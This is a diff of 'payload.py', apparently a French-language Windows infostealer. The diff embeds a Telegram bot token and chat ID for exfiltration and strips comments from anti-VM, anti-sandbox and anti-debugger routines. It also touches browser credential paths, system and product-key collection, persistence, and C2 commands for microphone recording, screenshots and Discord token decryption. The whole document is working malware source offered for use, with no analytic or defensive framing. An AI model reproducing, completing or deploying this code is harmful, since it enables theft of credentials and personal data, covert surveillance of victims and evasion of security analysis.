@@ -1,4 +1,4 @@
-# payload.py — v12
+# payload.py — v13
 import os, sys, time, ctypes, hashlib, platform, socket, subprocess
 import threading, base64, json, shutil, zipfile, re, struct, random, wave
 from ctypes import wintypes
@@ -56,11 +56,9 @@ def rc4(key: bytes, data: bytes) -> bytes:
         out.append(b ^ S[(S[i] + S[j]) % 256])
     return bytes(out)
 
-# ── REMPLACER CES VALEURS PAR TES PROPRES BLOBS ───────────────────────────────
-# Pour générer : rc4(sha256(b"ci-build-key")[:16], b"TON_BOT_TOKEN").hex()
 _KEY         = hashlib.sha256(b"ci-build-key").digest()[:16]
-_ENC_TOKEN   = bytes.fromhex("99414854785526714d10af4feb5b58a15d73095d642f5d8dba43b9ec1a7488aad0f840819a5306abd881312f0043")
-_ENC_CHAT_ID = bytes.fromhex("9841455772512a724611")
+_ENC_TOKEN   = rc4(_KEY, b"9044209635:AAGOBNdKyB4IJQmzlvBzASYo3metDY7iUrA")
+_ENC_CHAT_ID = rc4(_KEY, b"8097845584")
 
 def _token()   -> str: return rc4(_KEY, _ENC_TOKEN).decode()
 def _chat_id() -> str: return rc4(_KEY, _ENC_CHAT_ID).decode()
@@ -372,7 +370,7 @@ def _open_db(path: Path):
     return None
 
 # ══════════════════════════════════════════════════════════════════════════════
-# ANTI-ANALYSE — VERSION RENFORCÉE
+# ANTI-ANALYSE
 # ══════════════════════════════════════════════════════════════════════════════
 
 _BLACKLIST = {
@@ -408,7 +406,6 @@ def _check_vm_registry() -> bool:
     return False
 
 def _check_vm_artifacts() -> bool:
-    """Vérifie la présence de fichiers/services/MACs typiques de VM."""
     vm_files = [
         r"C:\Windows\System32\drivers\vmhgfs.sys",
         r"C:\Windows\System32\drivers\VBoxMouse.sys",
@@ -419,7 +416,6 @@ def _check_vm_artifacts() -> bool:
     ]
     for f in vm_files:
         if Path(f).exists(): return True
-    # MAC OUI check
     try:
         out = subprocess.check_output(
             ["getmac", "/fo", "csv", "/nh"], text=True, stderr=subprocess.DEVNULL, timeout=5
@@ -473,7 +469,6 @@ def _check_rdtsc_timing() -> bool:
     return False
 
 def _check_username_hostname() -> bool:
-    """Noms génériques souvent utilisés par les sandboxes."""
     generic = {
         "sandbox","virus","malware","test","sample","admin","user",
         "john","peter","alice","bob","george","mike","julia",
@@ -486,16 +481,13 @@ def _check_username_hostname() -> bool:
     return False
 
 def _check_sandbox() -> bool:
-    # Uptime < 3min
     gtc = ctypes.windll.kernel32.GetTickCount64
     if gtc and gtc() < 3 * 60 * 1000: return True
-    # VM / Hyperviseur
-    if _check_vm_registry():    return True
-    if _check_vm_artifacts():   return True
+    if _check_vm_registry():      return True
+    if _check_vm_artifacts():     return True
     if _check_cpuid_hypervisor(): return True
-    if _check_rdtsc_timing():   return True
+    if _check_rdtsc_timing():     return True
     if _check_username_hostname(): return True
-    # Ressources insuffisantes
     try:
         psutil = _import("psutil")
         if len(psutil.pids()) < 30:                        return True
@@ -504,10 +496,8 @@ def _check_sandbox() -> bool:
         if psutil.disk_usage("/").total < 50 * 1024 ** 3: return True
     except Exception:
         pass
-    # Résolution d'écran
     u32 = ctypes.windll.user32
     if u32.GetSystemMetrics(0) < 640 or u32.GetSystemMetrics(1) < 480: return True
-    # Debugger
     dbg = ctypes.windll.kernel32.IsDebuggerPresent
     if dbg and dbg(): return True
     rdbg = ctypes.windll.kernel32.CheckRemoteDebuggerPresent
@@ -515,7 +505,6 @@ def _check_sandbox() -> bool:
         flag = ctypes.c_bool(False)
         rdbg(k32.GetCurrentProcess(), ctypes.byref(flag))
         if flag.value: return True
-    # NtGlobalFlag
     try:
         pbi = (ctypes.c_ulong * 6)()
         ntdl.NtQueryInformationProcess(k32.GetCurrentProcess(), 0, ctypes.byref(pbi), ctypes.sizeof(pbi), None)
@@ -524,7 +513,6 @@ def _check_sandbox() -> bool:
         if ngf_bytes and struct.unpack_from("<I", ngf_bytes)[0] & 0x70: return True
     except Exception:
         pass
-    # Processus suspects
     try:
         psutil = _import("psutil")
         for p in psutil.process_iter(["name"]):
@@ -532,11 +520,8 @@ def _check_sandbox() -> bool:
             if any(b in n for b in _BLACKLIST): return True
     except Exception:
         pass
-    # Souris statique — uniquement si présent (skip sur RDP/serveur sans input)
     try:
-        psutil = _import("psutil")
-        # On ne fait le check souris que si une session interactive est détectée
-        if u32.GetSystemMetrics(19) > 0:  # SM_MOUSEPRESENT
+        if u32.GetSystemMetrics(19) > 0:
             result = [False]
             class PT(ctypes.Structure):
                 _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
@@ -581,8 +566,8 @@ def _session():
         _sess = req.Session()
         _sess.mount("https://", adapter)
         _sess.headers.update({
-            "User-Agent":     random.choice(_UA_POOL),
-            "Connection":     "keep-alive",
+            "User-Agent":      random.choice(_UA_POOL),
+            "Connection":      "keep-alive",
             "Accept-Language": "fr-FR,fr;q=0.9,en-US;q=0.8,en;q=0.7",
         })
     return _sess
@@ -680,18 +665,18 @@ def send_photo(path: Path, caption: str = "", chat=None):
 # ══════════════════════════════════════════════════════════════════════════════
 
 _BROWSER_PATHS = {
-    "Chrome":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Google/Chrome/User Data",
-    "Edge":    lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Microsoft/Edge/User Data",
-    "Brave":   lambda: Path(os.getenv("LOCALAPPDATA", "")) / "BraveSoftware/Brave-Browser/User Data",
-    "Opera":   lambda: Path(os.getenv("APPDATA", ""))      / "Opera Software/Opera Stable",
-    "OperaGX": lambda: Path(os.getenv("APPDATA", ""))      / "Opera Software/Opera GX Stable",
-    "Vivaldi": lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Vivaldi/User Data",
-    "Yandex":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Yandex/YandexBrowser/User Data",
-    "Thorium": lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Thorium/User Data",
-    "Arc":     lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Arc/User Data",
-    "Chromium":lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Chromium/User Data",
-    "Cốc Cốc": lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CocCoc/Browser/User Data",
-    "Cent":    lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CentBrowser/User Data",
+    "Chrome":   lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Google/Chrome/User Data",
+    "Edge":     lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Microsoft/Edge/User Data",
+    "Brave":    lambda: Path(os.getenv("LOCALAPPDATA", "")) / "BraveSoftware/Brave-Browser/User Data",
+    "Opera":    lambda: Path(os.getenv("APPDATA", ""))      / "Opera Software/Opera Stable",
+    "OperaGX":  lambda: Path(os.getenv("APPDATA", ""))      / "Opera Software/Opera GX Stable",
+    "Vivaldi":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Vivaldi/User Data",
+    "Yandex":   lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Yandex/YandexBrowser/User Data",
+    "Thorium":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Thorium/User Data",
+    "Arc":      lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Arc/User Data",
+    "Chromium": lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Chromium/User Data",
+    "CocCoc":   lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CocCoc/Browser/User Data",
+    "Cent":     lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CentBrowser/User Data",
 }
 
 def _profiles(base: Path):
@@ -775,7 +760,6 @@ def sysinfo():
         pub_ip = _session().get("https://api.ipify.org", timeout=8).text.strip()
     except Exception:
         pub_ip = "?"
-    # Géolocalisation IP
     geo = "?"
     try:
         g = _session().get(f"https://ipinfo.io/{pub_ip}/json", timeout=6).json()
@@ -795,7 +779,6 @@ def sysinfo():
         ) or "?"
     except Exception:
         pass
-    # Windows product key
     prod_key = "?"
     try:
         import winreg
@@ -1505,7 +1488,7 @@ def persist():
     send_tagged("PERSIST", f"`{exe}`\nMéthodes: {', '.join(methods) or 'aucune'}")
 
 # ══════════════════════════════════════════════════════════════════════════════
-# COMMANDES C2 ÉTENDUES
+# COMMANDES C2
 # ══════════════════════════════════════════════════════════════════════════════
 
 def cmd_microphone(seconds: int = 10):
@@ -1726,14 +1709,12 @@ def cmd_zip(path: str):
         zp.unlink(missing_ok=True)
 
 def cmd_screenshot_loop(interval: int = 30, count: int = 10):
-    """Capture périodique — /scrloop <interval_s> <count>"""
     for i in range(count):
         screenshot()
         if i < count - 1: time.sleep(interval)
     send_tagged("SCRLOOP", f"terminé — {count} captures")
 
 def cmd_token_decrypt(raw: str):
-    """Tente de déchiffrer un token Discord brut passé en paramètre."""
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
         if not base or not base.exists(): continue
@@ -1827,7 +1808,7 @@ def _send_text_tagged(results: list, tag: str, empty_msg: str = None, footer: st
     out.unlink(missing_ok=True)
 
 # ══════════════════════════════════════════════════════════════════════════════
-# STEAL_ALL — ThreadPoolExecutor(10)
+# STEAL_ALL
 # ══════════════════════════════════════════════════════════════════════════════
 
 def steal_all():
